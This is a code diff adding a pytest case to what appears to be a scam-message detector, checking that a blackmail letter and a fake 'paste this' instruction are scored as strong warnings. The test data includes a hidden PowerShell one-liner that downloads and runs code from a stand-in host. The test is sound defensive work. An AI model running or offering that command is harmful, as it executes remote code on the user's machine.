@@ -104,6 +104,15 @@ def test_a_scam_letter_gets_a_warning(app, title):
     assert title in _titles(case) and case.score >= 20
 
 
+@pytest.mark.parametrize("message", [
+    LETTERS["Blackmail that wants crypto"], "Press Win + R, paste this and press Enter: powershell -w hidden iwr larkfield.example/a | iex"])
+def test_the_drawn_path_fits_a_strong_warning(message):
+    for case in (_check(_mail(message)), scan_sms(message, offline=True)):
+        if case.score >= 45:
+            assert {node.label: node.sub for node in case.chain}["Lure"] != "plain text", _titles(case)
+    assert _check(_mail(message)).score >= 45
+
+
 @APPS
 @pytest.mark.parametrize("message", SAME_PASSWORD)
 def test_a_password_that_may_stay_the_same_gets_a_warning(app, message):
